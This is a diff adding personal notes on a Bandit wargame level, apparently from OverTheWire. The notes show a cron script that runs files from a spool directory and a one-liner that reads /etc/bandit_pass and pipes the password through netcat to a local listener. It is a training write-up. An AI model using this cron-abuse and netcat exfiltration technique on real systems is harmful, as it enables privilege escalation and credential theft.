@@ -1,0 +1,32 @@
+pass-1: 
+
+echo 'cat /etc/bandit_pass/$(whoami) | nc localhost 30321' > myscript.sh; chmod 755 myscript.sh; chown bandit23 myscript.sh; nc -l 30321
+
+pass: 
+
+as before, ll /etc/cron.d, see cronjob_bandit24, cat /etc/cron.d/cronjob_bandit24, it targets a script in /usr/bin/cronjob_bandit24.sh, so we cat /usr/bin/cronjob_bandit24.sh and see this:
+
+#!/bin/bash
+
+myname=$(whoami)
+
+cd /var/spool/$myname/foo
+echo "Executing and deleting all scripts in /var/spool/$myname/foo:"
+for i in * .*;
+do
+    if [ "$i" != "." -a "$i" != ".." ];
+    then
+        echo "Handling $i"
+        owner="$(stat --format "%U" ./$i)"
+        if [ "${owner}" = "bandit23" ]; then
+            timeout -s 9 60 ./$i
+        fi
+        rm -f ./$i
+    fi
+done
+
+We need to make a command to cat /etc/bandit_pass/bandit24 and send it my at bandit23.
+notably, the script need to be executable, owned by bandit23, and located at /var/spool/bandit24/foo
+
+The following used the trick from suconnect to elegantly send the password:
+echo 'cat /etc/bandit_pass/$(whoami) | nc localhost 30321' > myscript.sh; chmod 755 myscript.sh; chown bandit23 myscript.sh; nc -l 30321
